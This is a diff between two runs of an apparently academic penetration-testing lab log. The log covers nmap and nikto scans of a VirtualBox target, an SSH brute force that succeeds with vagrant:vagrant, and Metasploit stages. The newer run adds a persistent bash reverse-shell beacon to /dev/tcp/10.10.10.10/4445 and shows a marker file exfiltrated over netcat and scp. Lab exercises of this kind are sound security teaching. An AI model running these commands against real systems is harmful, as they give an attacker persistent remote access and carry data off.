@@ -1,10 +1,9 @@
-[rsh kali try 1 rc=0: Warning: Permanently added '[127.0.0.1]:2222' (ED25519) to the list of known hosts.]
 Warning: Permanently added '[127.0.0.1]:2222' (ED25519) to the list of known hosts.
 [sudo] password for kali: === start the capture ===
 === 4.1 reconnaissance: nmap -sS -sV -p- ===
-Starting Nmap 7.99 ( https://nmap.org ) at 2026-12-14 08:20 -0500
+Starting Nmap 7.99 ( https://nmap.org ) at 2026-12-14 09:09 -0500
 Nmap scan report for 10.10.10.20
-Host is up (0.00085s latency).
+Host is up (0.0015s latency).
 Not shown: 65524 filtered tcp ports (no-response)
 PORT     STATE  SERVICE     VERSION
 21/tcp   open   ftp         ProFTPD 1.3.5
@@ -18,11 +17,11 @@ PORT     STATE  SERVICE     VERSION
 6697/tcp open   irc         UnrealIRCd
 8080/tcp open   http        Jetty 8.1.7.v20120910
 8181/tcp closed intermapper
-MAC Address: 08:00:27:4D:C5:A5 (Oracle VirtualBox virtual NIC)
+MAC Address: 08:00:27:11:B1:07 (Oracle VirtualBox virtual NIC)
 Service Info: Hosts: 127.0.1.1, UBUNTU, irc.TestIRC.net; OSs: Unix, Linux; CPE: cpe:/o:linux:linux_kernel
 
 Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
-Nmap done: 1 IP address (1 host up) scanned in 95.61 seconds
+Nmap done: 1 IP address (1 host up) scanned in 120.80 seconds
 === 4.1b web root probe ===
 <!DOCTYPE HTML PUBLIC "-//W3C//DTD HTML 3.2 Final//EN">
 <html>
@@ -58,17 +57,17 @@ http_code=200
 + Target Hostname:    10.10.10.20
 + Target Port:        80
 + Platform:           Unknown
-+ Start Time:         2026-12-14 08:21:38 (GMT-5)
++ Start Time:         2026-12-14 09:11:09 (GMT-5)
 ---------------------------------------------------------------------------
 + Server: Apache/2.4.7 (Ubuntu)
 + [750500] /: Directory indexing found. See: CWE-548
 + No CGI Directories found (use '-C all' to force check all possible dirs). CGI tests skipped.
-+ [999990] OPTIONS: Allowed HTTP Methods: GET, HEAD, POST, OPTIONS .
-+ [013587] /: Suggested security header missing: strict-transport-security. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Strict-Transport-Security
++ [999990] OPTIONS: Allowed HTTP Methods: POST, OPTIONS, GET, HEAD .
++ [013587] /: Suggested security header missing: referrer-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Referrer-Policy
 + [013587] /: Suggested security header missing: content-security-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/CSP
 + [013587] /: Suggested security header missing: x-content-type-options. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/X-Content-Type-Options
-+ [013587] /: Suggested security header missing: referrer-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Referrer-Policy
 + [013587] /: Suggested security header missing: permissions-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Permissions-Policy
++ [013587] /: Suggested security header missing: strict-transport-security. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Strict-Transport-Security
 + [600050] Apache/2.4.7 appears to be outdated (current is at least 2.4.68).
 + [750500] /./: Directory indexing found. See: CWE-548
 + [000327] /./: Appending '/./' to a directory allows indexing.
@@ -93,7 +92,7 @@ http_code=200
 + [007342] /: X-Frame-Options header is deprecated and was replaced with the Content-Security-Policy HTTP header with the frame-ancestors directive. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/X-Frame-Options
 + [007352] /: The X-Content-Type-Options header is not set. This could allow the user agent to render the content of the site in a different fashion to the MIME type. See: https://www.netsparker.com/web-vulnerability-scanner/vulnerabilities/missing-content-type-header/
 + 8225 requests: 0 errors and 30 items reported on the remote host
-+ End Time:           2026-12-14 08:22:02 (GMT-5) (24 seconds)
++ End Time:           2026-12-14 09:11:47 (GMT-5) (38 seconds)
 ---------------------------------------------------------------------------
 + 1 host(s) tested
 === 4.3-4.7 metasploit stages ===
@@ -243,7 +242,7 @@ resource (/tmp/part4.rc)> run
 [*] Starting bruteforce
 [*] 10.10.10.20:22 SSH - Testing User/Pass combinations
 [+] Success: 'vagrant:vagrant' 'uid=900(vagrant) gid=900(vagrant) groups=900(vagrant),27(sudo) Linux ubuntu 3.13.0-24-generic #46-Ubuntu SMP Thu Apr 10 19:11:08 UTC 2014 x86_64 x86_64 x86_64 GNU/Linux '
-[*] SSH session 1 opened (10.10.10.10:38615 -> 10.10.10.20:22) at 2026-12-14 08:23:20 -0500
+[*] SSH session 1 opened (10.10.10.10:46259 -> 10.10.10.20:22) at 2026-12-14 09:13:27 -0500
 [*] Scanned 1 of 1 hosts (100% complete)
 [*] Auxiliary module execution completed
 resource (/tmp/part4.rc)> sleep 20
@@ -254,7 +253,7 @@ Active sessions
 
   Id  Name  Type         Information                   Connection
   --  ----  ----         -----------                   ----------
-  1         shell linux  SSH vagrant @ 10.10.10.20:22  10.10.10.10:38615 -> 10.10.10.20:22 (10.10.10.20)
+  1         shell linux  SSH vagrant @ 10.10.10.20:22  10.10.10.10:46259 -> 10.10.10.20:22 (10.10.10.20)
 
 resource (/tmp/part4.rc)> echo === stage 5a post exploitation over that session ===
 [*] exec: echo === stage 5a post exploitation over that session ===
@@ -280,12 +279,19 @@ ExitOnSession => false
 resource (/tmp/part4.rc)> exploit -j
 [*] Exploit running as background job 0.
 [*] Exploit completed, but no session was created.
-resource (/tmp/part4.rc)> sleep 170
+resource (/tmp/part4.rc)> sleep 20
 [*] Started reverse TCP handler on 10.10.10.10:4445 
-resource (/tmp/part4.rc)> echo === stage 5c the session that opened by itself ===
-[*] exec: echo === stage 5c the session that opened by itself ===
+resource (/tmp/part4.rc)> echo === stage 5b beacon: a persistent loop on the target ===
+[*] exec: echo === stage 5b beacon: a persistent loop on the target ===
 
-=== stage 5c the session that opened by itself ===
+=== stage 5b beacon: a persistent loop on the target ===
+resource (/tmp/part4.rc)> sessions -C "nohup bash -c 'while true; do bash -i >& /dev/tcp/10.10.10.10/4445 0>&1; sleep 20; done' >/dev/null 2>&1 &"
+[-] Session #1 is not a Meterpreter shell. Skipping...
+resource (/tmp/part4.rc)> sleep 150
+resource (/tmp/part4.rc)> echo === stage 5c the channel that opened by itself ===
+[*] exec: echo === stage 5c the channel that opened by itself ===
+
+=== stage 5c the channel that opened by itself ===
 resource (/tmp/part4.rc)> sessions -l
 
 Active sessions
@@ -293,7 +299,7 @@ Active sessions
 
   Id  Name  Type         Information                   Connection
   --  ----  ----         -----------                   ----------
-  1         shell linux  SSH vagrant @ 10.10.10.20:22  10.10.10.10:38615 -> 10.10.10.20:22 (10.10.10.20)
+  1         shell linux  SSH vagrant @ 10.10.10.20:22  10.10.10.10:46259 -> 10.10.10.20:22 (10.10.10.20)
 
 resource (/tmp/part4.rc)> sessions -C "crontab -r; crontab -l"
 [-] Session #1 is not a Meterpreter shell. Skipping...
@@ -324,15 +330,26 @@ stty: 'standard input': Inappropriate ioctl for device
 stty: 'standard input': Inappropriate ioctl for device
 [4mmsf[0m exploit([1m[31mmulti/handler[0m) [0m> stty: 'standard input': Inappropriate ioctl for device
 === 4.8 exfiltration of the marker file ===
-CNE417_EXFIL_MARKER lab evidence Mon Dec 14 01:26:51 PM UTC 2026
+CNE417_EXFIL_MARKER lab evidence Mon Dec 14 02:18:26 PM UTC 2026
 listening on [any] 9001 ...
-
-ssh: connect to host 10.10.10.20 port 2220: Connection timed out
-ssh: connect to host 10.10.10.20 port 2220: Connection timed out
+Warning: Permanently added '10.10.10.20' (ED25519) to the list of known hosts.
+** WARNING: connection is not using a post-quantum key exchange algorithm.
+** This session may be vulnerable to "store now, decrypt later" attacks.
+** The server may need to be upgraded. See https://openssh.com/pq.html
+Warning: Permanently added '10.10.10.20' (ED25519) to the list of known hosts.
+** WARNING: connection is not using a post-quantum key exchange algorithm.
+** This session may be vulnerable to "store now, decrypt later" attacks.
+** The server may need to be upgraded. See https://openssh.com/pq.html
+connect to [10.10.10.10] from (UNKNOWN) [10.10.10.20] 60181
+-rw-rw-r-- 1 vagrant vagrant 65 Dec 14 14:18 /tmp/exfil-marker.txt
 --- received on kali over netcat:
+CNE417_EXFIL_MARKER lab evidence Mon Dec 14 02:18:26 PM UTC 2026
 --- the same file over scp (encrypted):
-ssh: connect to host 10.10.10.20 port 2220: Connection timed out
-cat: /tmp/exfil-received-scp.txt: No such file or directory
+Warning: Permanently added '10.10.10.20' (ED25519) to the list of known hosts.
+** WARNING: connection is not using a post-quantum key exchange algorithm.
+** This session may be vulnerable to "store now, decrypt later" attacks.
+** The server may need to be upgraded. See https://openssh.com/pq.html
+CNE417_EXFIL_MARKER lab evidence Mon Dec 14 02:18:26 PM UTC 2026
 === stop the capture ===
 File name:           /home/kali/cne417/pcaps/part4-custom-attack.pcap
 File type:           Wireshark/tcpdump/... - pcap
@@ -342,15 +359,15 @@ Packet size limit:   file hdr: 262144 bytes
 Number of packets:   150 k
 File size:           21 MB
 Data size:           18 MB
-Capture duration:    809.501786 seconds
-Earliest packet time: 2026-12-14 08:19:56.771265
-Latest packet time:   2026-12-14 08:33:26.273051
-Data byte rate:      23 kBps
-Data bit rate:       184 kbps
-Average packet size: 124.11 bytes
-Average packet rate: 185 packets/s
-SHA256:              2b20e09fe2b1fb7baadfbeb854c25efe3015e816ef4a3601d37bab6579f3ad57
-SHA1:                ab953ee8869c0ba43bf01614ea6dc82870dfa274
+Capture duration:    564.018910 seconds
+Earliest packet time: 2026-12-14 09:09:06.196155
+Latest packet time:   2026-12-14 09:18:30.215065
+Data byte rate:      33 kBps
+Data bit rate:       264 kbps
+Average packet size: 124.13 bytes
+Average packet rate: 266 packets/s
+SHA256:              1ca9a9db07ab3bd1150f233cbfbfdd57c516fc8e27c65c82e521c65f84a20b46
+SHA1:                8528366700228c5069592d794d1f091c53f4e8b7
 Strict time order:   False
 Number of interfaces in file: 1
 Interface #0 info:
@@ -359,4 +376,4 @@ Interface #0 info:
                      Time precision = microseconds (6)
                      Time ticks per second = 1000000
                      Number of stat entries = 0
-                     Number of packets = 150116
+                     Number of packets = 150398
